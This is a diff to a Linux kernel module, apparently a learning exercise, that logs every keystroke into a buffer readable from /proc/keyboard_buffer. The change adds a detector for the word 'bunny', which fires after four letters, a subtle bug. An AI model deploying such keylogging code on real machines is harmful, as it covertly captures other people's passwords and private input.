@@ -5,6 +5,7 @@
  *  sudo dmesg | tail  //to see kernel messages
  *  lsmod | grep key_stroke_logger  //to see if module is loaded
  *  sudo  cat /proc/keyboard_buffer //to print out the logged keys
+ *  sudo dmesg | tail -n 20 //see kernel messages
  */
 #include <linux/module.h>
 #include <linux/kernel.h>
@@ -15,6 +16,7 @@
 #include <linux/keyboard.h>
 #include "circular_buffer.h"
 #include <linux/input-event-codes.h>
+#include <linux/kd.h>      // for kd_mksound()
 
 #define PROC_NAME "keyboard_buffer"
 
@@ -62,6 +64,9 @@ static const char keymap[256] = {
 
 };
 
+char *illegal_word = "bunny";
+int count = 0;
+
 
 /* --- procfs read --- */
 static ssize_t proc_read(struct file *file, char __user *buf,
@@ -95,6 +100,12 @@ static int kb_notifier_cb(struct notifier_block *nb,
 		if (ch) {
     		cbuf_put(&kb_buffer, ch);
 		}	
+		if (ch == illegal_word[count]) {
+			count++;
+		} else {
+			count=0;
+		}
+		(count==4) ? printk("Illegal word!") : (void)0;
     }
     return NOTIFY_OK;
 }
